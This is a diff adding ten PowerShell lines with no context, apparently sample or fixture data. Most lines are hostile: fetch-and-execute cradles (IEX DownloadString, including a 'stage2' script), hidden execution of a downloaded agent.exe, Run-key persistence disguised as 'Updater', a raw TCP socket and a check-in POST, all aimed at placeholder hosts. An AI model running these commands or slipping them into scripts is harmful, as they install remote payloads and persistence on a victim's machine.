@@ -1,0 +1,10 @@
+IEX (New-Object Net.WebClient).DownloadString('http://example.com/a.ps1')
+Invoke-WebRequest -Uri 'http://example.com/tools/agent.exe' -OutFile 'C:\Users\Public\agent.exe'
+Start-Process -FilePath 'C:\Users\Public\agent.exe' -ArgumentList '/quiet' -WindowStyle Hidden
+$c = New-Object System.Net.Sockets.TCPClient('192.0.2.10',443)
+Write-Host "Hello from example.com" -ForegroundColor Green
+Set-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'Updater' -Value 'C:\Users\Public\agent.exe'
+(New-Object Net.WebClient).DownloadFile('http://198.51.100.7/update.bin','C:\Users\Public\update.bin')
+Invoke-RestMethod -Uri 'https://example.com/api/v1/checkin' -Method Post -Body 'host=demo'
+Test-NetConnection -ComputerName 203.0.113.25 -Port 8080
+$u = 'http://example.com/stage2.ps1'; IEX (New-Object Net.WebClient).DownloadString($u)
